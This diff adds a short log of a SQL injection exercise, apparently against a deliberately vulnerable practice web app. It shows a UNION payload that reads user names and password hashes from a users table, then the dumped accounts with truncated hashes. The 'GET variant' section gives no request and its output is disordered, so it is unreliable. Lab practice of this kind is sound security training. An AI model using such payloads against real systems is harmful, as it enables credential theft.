@@ -1,0 +1,28 @@
+# SQL injection: UNION query to read the users table
+# level=low  2026-12-20 03:54:25 +0500
+$ POST /vulnerabilities/sqli/  id=1' UNION SELECT user, password FROM users#
+
+First name: admin
+Surname: admin
+First name: admin
+Surname: 5f4dcc3b... (hash truncated)
+First name: gordonb
+Surname: e99a18c4... (hash truncated)
+First name: 1337
+Surname: 8d3533d7... (hash truncated)
+First name: pablo
+Surname: 0d107d09... (hash truncated)
+First name: smithy
+Surname: 5f4dcc3b... (hash truncated)
+admin
+
+# (GET variant, for builds where the form uses GET)
+admin
+Surname: admin
+admin
+Surname: 5f4dcc3b... (hash truncated)
+Surname: e99a18c4... (hash truncated)
+Surname: 8d3533d7... (hash truncated)
+Surname: 0d107d09... (hash truncated)
+Surname: 5f4dcc3b... (hash truncated)
+admin
